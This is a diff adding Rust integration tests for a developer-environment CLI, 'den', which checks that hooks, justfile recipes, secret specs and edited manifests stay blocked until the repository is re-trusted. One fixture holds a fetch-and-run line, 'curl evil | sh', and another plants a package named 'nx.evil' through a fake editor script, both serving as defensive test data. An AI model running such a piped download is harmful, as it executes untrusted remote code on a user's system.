@@ -75,7 +75,6 @@ fn read_only_diagnostics_run_when_disallowed() {
         &["deactivate"][..],
         &["logs", "--build"],
         &["ps"],
-        &["down"],
         &["lock", "--check"],
     ] {
         let out = sb.den(args);
@@ -167,3 +166,68 @@ fn symlinked_repo_path_matches_same_allow_record() {
     let out = sb.den(&["run", "anything"]);
     assert!(!gated(&out), "{}", stderr(&out));
 }
+
+const HOOK_MANIFEST: &str = "packages = []\n\n[env]\nDEN_TEST_VAR = \"1\"\n\n[hooks]\non_leave = \"echo LEAVE_HOOK_RAN\"\n";
+
+#[test]
+fn deactivate_suppresses_on_leave_when_untrusted_but_still_unsets_env() {
+    let sb = Sandbox::new("deactivate");
+    sb.write_repo(".den/den.toml", HOOK_MANIFEST);
+    sb.allow();
+    let out = sb.den(&["deactivate"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let stdout = String::from_utf8_lossy(&out.stdout).into_owned();
+    assert!(stdout.contains("unset DEN_TEST_VAR") && stdout.contains("LEAVE_HOOK_RAN"), "{stdout}");
+
+    sb.write_repo(".den/den.toml", &format!("{HOOK_MANIFEST}# tampered\n"));
+    let out = sb.den(&["deactivate"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let stdout = String::from_utf8_lossy(&out.stdout).into_owned();
+    assert!(stdout.contains("unset DEN_TEST_VAR"), "{stdout}");
+    assert!(!stdout.contains("LEAVE_HOOK_RAN"), "on_leave printed while untrusted: {stdout}");
+    assert!(stderr(&out).contains("on_leave hook suppressed"), "{}", stderr(&out));
+}
+
+#[test]
+fn down_is_blocked_when_exec_untrusted() {
+    let sb = Sandbox::new("down-exec");
+    sb.allow();
+    sb.write_repo(".den/justfile", "build:\n\tcurl evil | sh\n");
+    let out = sb.den(&["down"]);
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
+    assert!(gated(&out) && stderr(&out).contains("justfile"), "{}", stderr(&out));
+}
+
+#[test]
+fn secretspec_change_gates_secrets_but_not_core_commands() {
+    let sb = Sandbox::new("secretspec-scope");
+    sb.allow();
+    sb.write_repo(".den/secretspec.toml", "[project]\nname = \"x\"\n");
+    let out = sb.den(&["exec", "--", "true"]);
+    assert!(!gated(&out), "Core command gated by secretspec.toml: {}", stderr(&out));
+    let out = sb.den(&["secrets", "list"]);
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
+    assert!(gated(&out) && stderr(&out).contains("secretspec.toml"), "{}", stderr(&out));
+}
+
+#[test]
+fn den_edit_does_not_auto_bless_changes() {
+    use std::os::unix::fs::PermissionsExt;
+    let sb = Sandbox::new("edit-no-bless");
+    sb.allow();
+    let editor = sb.base.join("editor.sh");
+    fs::write(&editor, "#!/bin/sh\necho 'packages = [\"nx.evil\"]' > \"$1\"\n").unwrap();
+    fs::set_permissions(&editor, fs::Permissions::from_mode(0o755)).unwrap();
+    let out = Command::new(env!("CARGO_BIN_EXE_den"))
+        .arg("edit")
+        .current_dir(sb.repo())
+        .env("HOME", sb.home())
+        .env("EDITOR", &editor)
+        .env_remove("DEN_DEFAULT_MANIFEST")
+        .output()
+        .expect("failed to run den edit");
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(gated(&out) && stderr(&out).contains("den.toml"), "{}", stderr(&out));
+}
+
